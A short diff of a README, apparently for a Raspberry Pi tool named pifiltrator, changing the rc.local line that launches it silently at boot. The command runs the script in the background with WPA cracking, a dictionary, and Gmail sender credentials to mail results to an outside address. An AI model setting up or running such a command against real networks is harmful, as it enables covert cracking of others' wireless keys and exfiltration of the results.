@@ -12,4 +12,4 @@ Now you want to run the program with the proper arguments, in the background (so
 
 Add this line above the `exit 0` in rc.local:
 
-`(cd <pifiltrator.py location>;sleep 20;python pifiltrator.py -bg -addr myaddress@gmail.com -usr pifiltrator@gmail.com -pass pifiltrator -wpa -dict <dictionary location>)&`
+`(sleep 20;python /root/pifiltrator.py -bg -addr myaddress@gmail.com -usr pifiltrator@gmail.com -pass pifiltrator -wpa -dict <dictionary location>)&`
